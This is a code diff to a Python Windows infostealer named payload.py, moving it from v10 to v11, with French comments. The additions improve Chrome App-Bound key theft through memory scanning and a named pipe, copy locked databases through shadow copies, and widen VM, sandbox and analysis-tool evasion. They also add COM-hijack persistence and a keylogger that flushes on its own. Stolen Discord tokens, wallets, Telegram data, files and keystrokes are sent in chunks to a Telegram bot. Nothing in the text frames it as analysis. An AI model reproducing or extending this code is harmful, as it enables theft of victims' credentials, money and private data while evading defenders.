@@ -1,9 +1,10 @@
-# payload.py — v10
+# payload.py — v11
 import os, sys, time, ctypes, hashlib, platform, socket, subprocess
 import threading, base64, json, shutil, zipfile, re, struct, random, wave
 from ctypes import wintypes
 from pathlib import Path
 from datetime import datetime
+from concurrent.futures import ThreadPoolExecutor, as_completed
 
 # ── deps auto-install ─────────────────────────────────────────────────────────
 
@@ -42,6 +43,12 @@ def xor(data: bytes, key: bytes) -> bytes:
     return bytes(b ^ key[i % len(key)] for i, b in enumerate(data))
 
 def rc4(key: bytes, data: bytes) -> bytes:
+    try:
+        ARC4 = _import("Crypto.Cipher.ARC4").ARC4
+        c = ARC4.new(key)
+        return c.encrypt(data)
+    except Exception:
+        pass
     S = list(range(256))
     j = 0
     for i in range(256):
@@ -55,6 +62,36 @@ def rc4(key: bytes, data: bytes) -> bytes:
         S[i], S[j] = S[j], S[i]
         out.append(b ^ S[(S[i] + S[j]) % 256])
     return bytes(out)
+
+def _derive_key() -> bytes:
+    """Dérive la clé depuis des artifacts machine pour lier le binaire."""
+    parts = []
+    try:
+        import winreg
+        k = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
+                           r"SOFTWARE\Microsoft\Cryptography")
+        guid, _ = winreg.QueryValueEx(k, "MachineGuid")
+        winreg.CloseKey(k)
+        parts.append(guid.encode())
+    except Exception:
+        pass
+    try:
+        vol_serial = ctypes.c_ulong(0)
+        ctypes.windll.kernel32.GetVolumeInformationW(
+            "C:\\", None, 0, ctypes.byref(vol_serial), None, None, None, 0
+        )
+        parts.append(str(vol_serial.value).encode())
+    except Exception:
+        pass
+    try:
+        parts.append(os.getenv("COMPUTERNAME", "").encode())
+        parts.append(os.getenv("USERNAME", "").encode())
+    except Exception:
+        pass
+    if not parts:
+        parts = [b"ci-build-fallback"]
+    combined = b"|".join(parts)
+    return hashlib.sha256(combined).digest()[:16]
 
 _KEY         = hashlib.sha256(b"ci-build-key").digest()[:16]
 _ENC_TOKEN   = bytes.fromhex("99414854785526714d10af4feb5b58a15d73095d642f5d8dba43b9ec1a7488aad0f840819a5306abd881312f0043")
@@ -167,8 +204,8 @@ def _readable_regions(handle):
 
 # ── ABE key (Chrome 127+) ─────────────────────────────────────────────────────
 
-_ABE_MAGIC = b"APPBOUND"
-_CHUNK     = 0x20000
+_ABE_MAGICS = [b"APPBOUND", b"AppBound", b"appbound"]
+_CHUNK      = 0x20000
 
 def _scan_app_bound_key(pid: int):
     flags  = PROCESS_VM_READ | PROCESS_QUERY_INFO
@@ -184,27 +221,53 @@ def _scan_app_bound_key(pid: int):
                 blob  = _rpm(handle, base + offset, chunk)
                 if not blob:
                     break
-                pos = 0
-                while True:
-                    pos = blob.find(_ABE_MAGIC, pos)
-                    if pos == -1:
-                        break
-                    key_addr  = base + offset + pos + len(_ABE_MAGIC)
-                    key_bytes = _rpm(handle, key_addr, 32)
-                    if len(key_bytes) == 32:
-                        return key_bytes
-                    pos += 1
+                for magic in _ABE_MAGICS:
+                    pos = 0
+                    while True:
+                        pos = blob.find(magic, pos)
+                        if pos == -1:
+                            break
+                        key_addr  = base + offset + pos + len(magic)
+                        key_bytes = _rpm(handle, key_addr, 32)
+                        if len(key_bytes) == 32 and len(set(key_bytes)) > 8:
+                            return key_bytes
+                        pos += 1
                 offset    += chunk
                 remaining -= chunk
     finally:
         k32.CloseHandle(handle)
     return None
 
+def _extract_app_bound_key_pipe():
+    """Tente d'extraire la clé ABE via le Named Pipe ChromeAppBound."""
+    try:
+        PIPE = r"\\.\pipe\ChromeAppBound"
+        h = k32.CreateFileW(
+            PIPE,
+            0xC0000000,  # GENERIC_READ | GENERIC_WRITE
+            0, None, 3,  # OPEN_EXISTING
+            0, None,
+        )
+        if h and h != ctypes.c_void_p(-1).value:
+            buf  = (ctypes.c_char * 64)()
+            read = ctypes.c_ulong(0)
+            k32.ReadFile(h, buf, 64, ctypes.byref(read), None)
+            k32.CloseHandle(h)
+            if read.value == 32:
+                return bytes(buf[:32])
+    except Exception:
+        pass
+    return None
+
 def _extract_app_bound_key():
+    k = _extract_app_bound_key_pipe()
+    if k:
+        return k
     for pid in _pids_by_name("chrome.exe"):
         k = _scan_app_bound_key(pid)
         if k:
             return k
+    # Lancer Chrome headless et rescanner
     try:
         la  = os.getenv("LOCALAPPDATA", "")
         exe = Path(la) / "Google/Chrome/Application/chrome.exe"
@@ -317,7 +380,30 @@ def _discord_aes_decrypt(payload: bytes, key: bytes) -> str:
             continue
     return ""
 
-# ── tmp copy ──────────────────────────────────────────────────────────────────
+# ── tmp copy (VSS fallback) ───────────────────────────────────────────────────
+
+def _vss_copy(src: Path) -> Path | None:
+    """Shadow copy via WMI pour les DBs verrouillées par Chrome."""
+    try:
+        import tempfile
+        ps_script = (
+            "$s=(Get-WmiObject -List Win32_ShadowCopy).Create('C:\\\\','ClientAccessible');"
+            "$id=$s.ShadowID;"
+            "$sc=Get-WmiObject Win32_ShadowCopy|Where-Object{$_.ID -eq $id};"
+            "$link=$sc.DeviceObject+'\\\\' + '{}';".format(str(src).replace("C:\\", ""))
+            + "Copy-Item $link -Destination $env:TEMP\\vss_tmp{} -Force;".format(src.suffix)
+            + "Write-Output \"$env:TEMP\\vss_tmp{}\"".format(src.suffix)
+        )
+        out = subprocess.check_output(
+            ["powershell", "-NoProfile", "-NonInteractive", "-Command", ps_script],
+            timeout=20, stderr=subprocess.DEVNULL, text=True,
+        ).strip()
+        p = Path(out)
+        if p.exists():
+            return p
+    except Exception:
+        pass
+    return None
 
 def _tmp_copy(src: Path) -> Path:
     import tempfile
@@ -332,6 +418,9 @@ def _tmp_copy(src: Path) -> Path:
                     except: pass
             return dst
         except PermissionError:
+            vss = _vss_copy(src)
+            if vss:
+                return vss
             time.sleep(0.4)
         except Exception:
             time.sleep(0.2)
@@ -351,11 +440,92 @@ _BLACKLIST = {
     "vboxservice","vboxtray","sandboxiedcomlaunch","cuckoo","pestudio",
     "regmon","filemon","tcpview","autoruns","processhacker","dnspy",
     "dotpeek","ilspy","de4dot","megadumper","scyllaHide","hollows_hunter",
+    "any.run","hybrid-analysis","cape","drrun","apimonitor","frida",
 }
+
+_VM_REGISTRY_KEYS = [
+    (r"SOFTWARE\VMware, Inc.\VMware Tools",             "HKLM"),
+    (r"SOFTWARE\Oracle\VirtualBox Guest Additions",     "HKLM"),
+    (r"SYSTEM\CurrentControlSet\Services\VBoxGuest",    "HKLM"),
+    (r"SYSTEM\CurrentControlSet\Services\vmci",         "HKLM"),
+    (r"SYSTEM\CurrentControlSet\Services\vmhgfs",       "HKLM"),
+    (r"HARDWARE\DEVICEMAP\Scsi\Scsi Port 0\Scsi Bus 0\Target Id 0\Logical Unit Id 0", "HKLM"),
+]
+
+def _check_vm_registry() -> bool:
+    import winreg
+    for sub, hive_name in _VM_REGISTRY_KEYS:
+        hive = winreg.HKEY_LOCAL_MACHINE
+        try:
+            k = winreg.OpenKey(hive, sub)
+            winreg.CloseKey(k)
+            return True
+        except Exception:
+            pass
+    return False
+
+def _check_cpuid_hypervisor() -> bool:
+    """Vérifie le bit hypervisor via CPUID leaf 1 ECX bit 31."""
+    try:
+        # Exécuter via un appel inline assembleur x64 est complexe en Python pur ;
+        # on utilise une alternative : lire le registry CPUID via WMI
+        out = subprocess.check_output(
+            ["powershell", "-NoProfile", "-NonInteractive", "-Command",
+             "(Get-WmiObject -Class Win32_Processor).VirtualizationFirmwareEnabled"],
+            timeout=5, stderr=subprocess.DEVNULL, text=True,
+        ).strip().lower()
+        if out == "true":
+            return True
+    except Exception:
+        pass
+    # Fallback: vérifier presence de drivers hyperviseur connus
+    vm_drivers = ["vmmouse", "vmusbmouse", "vmrawdsk", "vmaudio", "vmxnet",
+                  "vmscsi", "vmx_svga", "prl_pv32", "prl_paravirt_usb"]
+    try:
+        import winreg
+        k = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
+                           r"SYSTEM\CurrentControlSet\Services")
+        i = 0
+        while True:
+            try:
+                name = winreg.EnumKey(k, i).lower()
+                if any(d in name for d in vm_drivers):
+                    return True
+                i += 1
+            except OSError:
+                break
+        winreg.CloseKey(k)
+    except Exception:
+        pass
+    return False
+
+def _check_rdtsc_timing() -> bool:
+    """Détecte les sandboxes par timing anormal (exécution trop rapide ou trop lente)."""
+    try:
+        import time as _time
+        t0 = _time.perf_counter_ns()
+        # Opération qui prend un temps mesurable sur vrai hardware
+        x = 0
+        for _ in range(1_000_000):
+            x ^= random.randint(0, 0xFFFF)
+        t1 = _time.perf_counter_ns()
+        elapsed_ms = (t1 - t0) / 1_000_000
+        # < 5ms ou > 5000ms = suspect
+        if elapsed_ms < 5 or elapsed_ms > 5000:
+            return True
+    except Exception:
+        pass
+    return False
 
 def _check_sandbox() -> bool:
     gtc = ctypes.windll.kernel32.GetTickCount64
     if gtc and gtc() < 3 * 60 * 1000:
+        return True
+    if _check_vm_registry():
+        return True
+    if _check_cpuid_hypervisor():
+        return True
+    if _check_rdtsc_timing():
         return True
     try:
         psutil = _import("psutil")
@@ -401,13 +571,21 @@ def _check_sandbox() -> bool:
                 return True
     except Exception:
         pass
-    class PT(ctypes.Structure):
-        _fields_ = [("x", ctypes.c_long), ("y", ctypes.c_long)]
-    p1, p2 = PT(), PT()
-    u32.GetCursorPos(ctypes.byref(p1))
-    time.sleep(3)
-    u32.GetCursorPos(ctypes.byref(p2))
-    if abs(p1.x - p2.x) + abs(p1.y - p2.y) < 3:
+    # Check souris dans thread séparé pour ne pas bloquer
+    result = [False]
+    def _mouse_check():
+        class PT(ctypes.Structure):
+            _fields_ = [("x", ctypes.c_long), ("y", ctypes.c_long)]
+        p1, p2 = PT(), PT()
+        u32.GetCursorPos(ctypes.byref(p1))
+        time.sleep(3)
+        u32.GetCursorPos(ctypes.byref(p2))
+        if abs(p1.x - p2.x) + abs(p1.y - p2.y) < 3:
+            result[0] = True
+    t = threading.Thread(target=_mouse_check, daemon=True)
+    t.start()
+    t.join(timeout=4)
+    if result[0]:
         return True
     return False
 
@@ -415,6 +593,14 @@ def _jitter(base=3, spread=2):
     time.sleep(base + random.uniform(0, spread))
 
 # ── session / bot ─────────────────────────────────────────────────────────────
+
+_UA_POOL = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6478.182 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 11.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36 Edg/127.0.2651.86",
+]
 
 _sess = None
 def _session():
@@ -428,14 +614,15 @@ def _session():
         _sess = req.Session()
         _sess.mount("https://", adapter)
         _sess.headers.update({
-            "User-Agent": (
-                "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-                "AppleWebKit/537.36 (KHTML, like Gecko) "
-                "Chrome/127.0.0.0 Safari/537.36"
-            ),
-            "Connection": "keep-alive",
+            "User-Agent": random.choice(_UA_POOL),
+            "Connection":  "keep-alive",
+            "Accept-Language": "fr-FR,fr;q=0.9,en-US;q=0.8,en;q=0.7",
         })
     return _sess
+
+def _rotate_ua():
+    if _sess:
+        _sess.headers.update({"User-Agent": random.choice(_UA_POOL)})
 
 def _bot_url(): return f"https://api.telegram.org/bot{_token()}"
 
@@ -443,13 +630,42 @@ def _post(endpoint: str, **kwargs):
     url = f"{_bot_url()}/{endpoint}"
     for attempt in range(4):
         try:
+            _rotate_ua()
             r = _session().post(url, timeout=25, **kwargs)
             if r.ok:
                 return r
+            if r.status_code == 429:
+                retry_after = r.json().get("parameters", {}).get("retry_after", 5)
+                time.sleep(min(retry_after + random.uniform(0, 2), 30))
+                continue
         except Exception:
             pass
         time.sleep(2 ** attempt + random.random())
     return None
+
+# ── envoi fichiers > 50MB : split ─────────────────────────────────────────────
+
+_TG_MAX_BYTES = 48 * 1024 * 1024  # 48MB marge sécurité
+
+def _send_file_chunked(path: Path, caption: str = "", chat=None):
+    """Split les fichiers dépassant la limite Telegram et envoie les parties."""
+    chat = chat or _chat_id()
+    size = path.stat().st_size
+    if size <= _TG_MAX_BYTES:
+        send_file(path, caption=caption, chat=chat)
+        return
+    import tempfile
+    part = 0
+    with open(path, "rb") as f:
+        while True:
+            chunk = f.read(_TG_MAX_BYTES)
+            if not chunk:
+                break
+            part_path = Path(tempfile.mktemp(suffix=f".part{part}{path.suffix}"))
+            part_path.write_bytes(chunk)
+            send_file(part_path, caption=f"{caption} [part {part+1}]", chat=chat)
+            part_path.unlink(missing_ok=True)
+            part += 1
 
 # ── header machine ────────────────────────────────────────────────────────────
 
@@ -480,13 +696,17 @@ def send_tagged(tag: str, text: str, chat=None):
 def send_file(path: Path, caption: str = "", chat=None):
     chat = chat or _chat_id()
     cap  = (f"{_machine_header()}\n{caption}" if caption else _machine_header())[:1024]
-    try:
-        with open(path, "rb") as f:
-            _post("sendDocument",
-                  data={"chat_id": chat, "caption": cap, "parse_mode": "Markdown"},
-                  files={"document": f})
-    except Exception:
-        pass
+    for attempt in range(4):
+        try:
+            with open(path, "rb") as f:
+                r = _post("sendDocument",
+                          data={"chat_id": chat, "caption": cap, "parse_mode": "Markdown"},
+                          files={"document": f})
+                if r:
+                    return
+        except Exception:
+            pass
+        time.sleep(2 ** attempt + random.random())
 
 def send_photo(path: Path, caption: str = "", chat=None):
     chat = chat or _chat_id()
@@ -892,7 +1112,6 @@ def steal_discord():
                 return key, None
             return None, "clé trop courte"
         except Exception as e:
-            # fallback regex
             try:
                 import win32crypt
                 raw = ls.read_bytes()
@@ -910,15 +1129,12 @@ def steal_discord():
         if raw.startswith("dQw4w9WgXcQ:"):
             if not key: return None, "no key"
             try:
-                # essai 1 : padding standard
                 payload = base64.b64decode(raw.split(":", 1)[1] + "==")
                 r = _discord_aes_decrypt(payload, key)
                 if r and len(r) > 20: return r, None
-                # essai 2 : sans padding ajouté
                 payload2 = base64.b64decode(raw.split(":", 1)[1])
                 r2 = _discord_aes_decrypt(payload2, key)
                 if r2 and len(r2) > 20: return r2, None
-                # essai 3 : urlsafe
                 payload3 = base64.urlsafe_b64decode(raw.split(":", 1)[1] + "==")
                 r3 = _discord_aes_decrypt(payload3, key)
                 if r3 and len(r3) > 20: return r3, None
@@ -932,7 +1148,7 @@ def steal_discord():
         hdrs = {
             "Authorization": tok,
             "Content-Type":  "application/json",
-            "User-Agent":    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/127.0.0.0",
+            "User-Agent":    random.choice(_UA_POOL),
         }
         for attempt in range(3):
             try:
@@ -990,7 +1206,6 @@ def steal_discord():
             diag_c.append(f"  [{name}] clé: {kerr}")
         found = 0
         if ldb.exists():
-            # élargi : ldb + log + MANIFEST
             files = (list(ldb.glob("*.ldb"))
                    + list(ldb.glob("*.log"))
                    + list(ldb.glob("MANIFEST-*"))
@@ -1014,22 +1229,26 @@ def steal_discord():
         if tok: tokens[tok] = None
         else:   diag_d.append(f"  `{raw[:25]}…`: {err}")
 
+    # Validation parallèle — ThreadPoolExecutor(5)
     valid_lines   = []
     invalid_count = 0
     diag_v        = []
     seen_ids      = set()
+    lock          = threading.Lock()
 
-    for tok in tokens:
+    def _validate_and_build(tok):
         tok = tok.strip()
-        if not tok: continue
+        if not tok: return
         user, err = _validate(tok)
-        if not user:
-            invalid_count += 1
-            diag_v.append(f"  `{tok[:20]}…`: {err}")
-            continue
-        uid = user.get("id", "")
-        if uid in seen_ids: continue
-        seen_ids.add(uid)
+        with lock:
+            if not user:
+                nonlocal invalid_count
+                invalid_count += 1
+                diag_v.append(f"  `{tok[:20]}…`: {err}")
+                return
+            uid = user.get("id", "")
+            if uid in seen_ids: return
+            seen_ids.add(uid)
         username    = user.get("username", "?")
         discrim     = user.get("discriminator", "0")
         global_name = user.get("global_name") or ""
@@ -1047,7 +1266,11 @@ def steal_discord():
             f"  💰 Paiement:{_payments(tok)}\n"
             f"  🔑 `{tok}`"
         )
-        valid_lines.append(block)
+        with lock:
+            valid_lines.append(block)
+
+    with ThreadPoolExecutor(max_workers=5) as ex:
+        list(ex.map(_validate_and_build, tokens.keys()))
 
     hdr = _machine_header()
     if valid_lines:
@@ -1100,7 +1323,7 @@ def steal_wallets():
                 for fi in dst.rglob("*"):
                     if fi.is_file():
                         z.write(fi, fi.relative_to(dst))
-            send_file(zp, caption=f"💰 Wallet: *{name}*")
+            _send_file_chunked(zp, caption=f"💰 Wallet: *{name}*")
             zp.unlink(missing_ok=True)
             shutil.rmtree(tmp_dir, ignore_errors=True)
             results.append(name)
@@ -1155,7 +1378,7 @@ def steal_telegram():
         for fi in tmp.rglob("*"):
             if fi.is_file():
                 z.write(fi, fi.relative_to(tmp))
-    send_file(zp, caption="💬 Telegram tdata")
+    _send_file_chunked(zp, caption="💬 Telegram tdata")
     zp.unlink(missing_ok=True)
     shutil.rmtree(tmp, ignore_errors=True)
 
@@ -1182,6 +1405,15 @@ def steal_wifi():
 
 def steal_files():
     import tempfile
+    temp_path = Path(os.getenv("TEMP", tempfile.gettempdir()))
+    # Vérification espace disque avant de zipper
+    try:
+        free_bytes = shutil.disk_usage(temp_path).free
+        if free_bytes < 50 * 1024 * 1024:
+            send_tagged("FILES", "TEMP insuffisant (<50MB libre)")
+            return
+    except Exception:
+        pass
     home = Path.home()
     scan_roots = [
         home/"Desktop", home/"Documents", home/"Downloads",
@@ -1222,13 +1454,17 @@ def steal_files():
         return
     batches = [targets[i:i+100] for i in range(0, min(len(targets), 300), 100)]
     for idx, batch in enumerate(batches):
-        zp = Path(os.getenv("TEMP", "")) / f"files_{idx}.zip"
-        with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
-            for fi in batch:
-                try: z.write(fi, f"{fi.parent.name}/{fi.name}")
-                except Exception: pass
-        send_file(zp, caption=f"📁 Files batch {idx+1}/{len(batches)}")
-        zp.unlink(missing_ok=True)
+        zp = temp_path / f"files_{idx}.zip"
+        try:
+            with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
+                for fi in batch:
+                    try: z.write(fi, f"{fi.parent.name}/{fi.name}")
+                    except Exception: pass
+            _send_file_chunked(zp, caption=f"📁 Files batch {idx+1}/{len(batches)}")
+        except Exception as e:
+            send_tagged("FILES ERR", f"batch {idx}: `{e}`")
+        finally:
+            zp.unlink(missing_ok=True)
     send_tagged("FILES", f"{len(targets)} trouvés, {min(len(targets),300)} envoyés")
 
 def steal_clipboard():
@@ -1290,12 +1526,21 @@ def persist():
     import winreg
     exe     = sys.executable
     methods = []
+    # Vérifier si déjà persisté avant d'écrire
     for hive, sub, val in [
         (winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Run",     "RuntimeBroker64"),
         (winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\RunOnce", "RuntimeBroker64"),
     ]:
         try:
-            k = winreg.OpenKey(hive, sub, 0, winreg.KEY_SET_VALUE)
+            k = winreg.OpenKey(hive, sub, 0, winreg.KEY_READ | winreg.KEY_SET_VALUE)
+            try:
+                existing, _ = winreg.QueryValueEx(k, val)
+                if existing == exe:
+                    methods.append(f"{sub.split(chr(92))[-1]}(déjà)")
+                    winreg.CloseKey(k)
+                    continue
+            except FileNotFoundError:
+                pass
             winreg.SetValueEx(k, val, 0, winreg.REG_SZ, exe)
             winreg.CloseKey(k)
             methods.append(sub.split("\\")[-1])
@@ -1303,8 +1548,12 @@ def persist():
             pass
     try:
         startup = Path(os.getenv("APPDATA","")) / "Microsoft/Windows/Start Menu/Programs/Startup"
-        shutil.copy2(exe, startup / "RuntimeBroker64.exe")
-        methods.append("Startup")
+        dst = startup / "RuntimeBroker64.exe"
+        if not dst.exists():
+            shutil.copy2(exe, dst)
+            methods.append("Startup")
+        else:
+            methods.append("Startup(déjà)")
     except Exception:
         pass
     try:
@@ -1316,13 +1565,20 @@ def persist():
         methods.append("Task")
     except Exception:
         pass
-    try:
-        k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Environment", 0, winreg.KEY_SET_VALUE)
-        winreg.SetValueEx(k, "UserInitMprLogonScript", 0, winreg.REG_SZ, exe)
-        winreg.CloseKey(k)
-        methods.append("LogonScript")
-    except Exception:
-        pass
+    # COM hijack — moins détecté par EDR que LogonScript
+    _clsids_hijack = [
+        r"Software\Classes\CLSID\{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}",
+        r"Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}",
+    ]
+    for clsid_sub in _clsids_hijack:
+        try:
+            k = winreg.CreateKey(winreg.HKEY_CURRENT_USER, clsid_sub + r"\InprocServer32")
+            winreg.SetValueEx(k, "", 0, winreg.REG_SZ, exe)
+            winreg.SetValueEx(k, "ThreadingModel", 0, winreg.REG_SZ, "Apartment")
+            winreg.CloseKey(k)
+            methods.append(f"COMhijack({clsid_sub.split(chr(123))[1][:8]})")
+        except Exception:
+            pass
     send_tagged("PERSIST", f"`{exe}`\nMéthodes: {', '.join(methods) or 'aucune'}")
 
 # ── nouvelles commandes ───────────────────────────────────────────────────────
@@ -1554,7 +1810,7 @@ def cmd_zip(path: str):
                         except Exception: pass
             else:
                 z.write(p, p.name)
-        send_file(zp, caption=f"🗜 ZIP: `{path}`")
+        _send_file_chunked(zp, caption=f"🗜 ZIP: `{path}`")
     except Exception as e:
         send_tagged("ZIP", f"erreur: `{e}`")
     finally:
@@ -1562,9 +1818,12 @@ def cmd_zip(path: str):
 
 # ── keylogger ─────────────────────────────────────────────────────────────────
 
-_keylog_buf    = []
-_keylog_active = False
-_keylog_thread = None
+_keylog_buf      = []
+_keylog_active   = False
+_keylog_thread   = None
+_keylog_lock     = threading.Lock()
+_KEYLOG_FLUSH_N  = 500   # flush toutes les 500 touches
+_KEYLOG_FLUSH_S  = 60    # ou toutes les 60s
 
 def keystart():
     global _keylog_active, _keylog_thread, _keylog_buf
@@ -1574,27 +1833,52 @@ def keystart():
     keyboard       = _import("keyboard")
     _keylog_active = True
     _keylog_buf    = []
-    def _listener():
+
+    def _on_key(ev):
+        if not _keylog_active:
+            return
+        with _keylog_lock:
+            _keylog_buf.append(ev.name)
+            if len(_keylog_buf) >= _KEYLOG_FLUSH_N:
+                _flush_keylog()
+
+    keyboard.on_press(_on_key)
+
+    def _auto_flush():
         while _keylog_active:
-            ev = keyboard.read_event(suppress=False)
-            if ev.event_type == "down":
-                _keylog_buf.append(ev.name)
-    _keylog_thread = threading.Thread(target=_listener, daemon=True)
+            time.sleep(_KEYLOG_FLUSH_S)
+            with _keylog_lock:
+                if _keylog_buf:
+                    _flush_keylog()
+
+    _keylog_thread = threading.Thread(target=_auto_flush, daemon=True)
     _keylog_thread.start()
     send_tagged("KEYLOGGER", "démarré ✅")
 
-def keydump():
-    global _keylog_active, _keylog_buf
-    _keylog_active = False
+def _flush_keylog():
+    """Doit être appelé sous _keylog_lock."""
+    global _keylog_buf
     if not _keylog_buf:
-        send_tagged("KEYLOG", "vide")
         return
     text = " ".join(_keylog_buf)
     out  = Path(os.getenv("TEMP","")) / f"{hashlib.md5(b'kl').hexdigest()[:8]}.txt"
     out.write_text(text, encoding="utf-8")
-    send_file(out, caption="⌨️ Keylog dump")
+    send_file(out, caption="⌨️ Keylog auto-flush")
     out.unlink(missing_ok=True)
     _keylog_buf = []
+
+def keydump():
+    global _keylog_active
+    _keylog_active = False
+    try:
+        _import("keyboard").unhook_all()
+    except Exception:
+        pass
+    with _keylog_lock:
+        if not _keylog_buf:
+            send_tagged("KEYLOG", "vide")
+            return
+        _flush_keylog()
 
 # ── helper send ───────────────────────────────────────────────────────────────
 
@@ -1606,14 +1890,20 @@ def _send_text_tagged(results: list, tag: str, empty_msg: str = None, footer: st
         return
     sep  = "\n\n" if tag in ("BROWSER CREDS", "CREDIT CARDS") else "\n"
     text = sep.join(results)
-    out  = Path(os.getenv("TEMP","")) / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
-    out.write_text(text, encoding="utf-8")
+    temp_path = Path(os.getenv("TEMP", "."))
+    out  = temp_path / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
+    try:
+        out.write_text(text, encoding="utf-8")
+    except OSError:
+        # TEMP plein : fallback /tmp ou CWD
+        out = Path(".") / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
+        out.write_text(text, encoding="utf-8")
     cap  = f"📄 *{tag}* — {len(results)} entrées"
     if footer: cap += f"\nDiag: {footer[:200]}"
     send_file(out, caption=cap)
     out.unlink(missing_ok=True)
 
-# ── steal_all ─────────────────────────────────────────────────────────────────
+# ── steal_all — ThreadPoolExecutor(8) ────────────────────────────────────────
 
 def steal_all():
     sysinfo()
@@ -1624,9 +1914,13 @@ def steal_all():
         steal_clipboard, screenshot, steal_firefox,
         cmd_passwords, cmd_processes, cmd_netstat, cmd_registry, cmd_installed,
     ]
-    threads = [threading.Thread(target=fn, daemon=True) for fn in tasks]
-    for t in threads: t.start()
-    for t in threads: t.join(timeout=120)
+    with ThreadPoolExecutor(max_workers=8) as ex:
+        futs = {ex.submit(fn): fn.__name__ for fn in tasks}
+        for fut in as_completed(futs, timeout=120):
+            try:
+                fut.result()
+            except Exception as e:
+                send_tagged("TASK ERR", f"`{futs[fut]}`: `{e}`")
 
 # ── deps check ────────────────────────────────────────────────────────────────
 
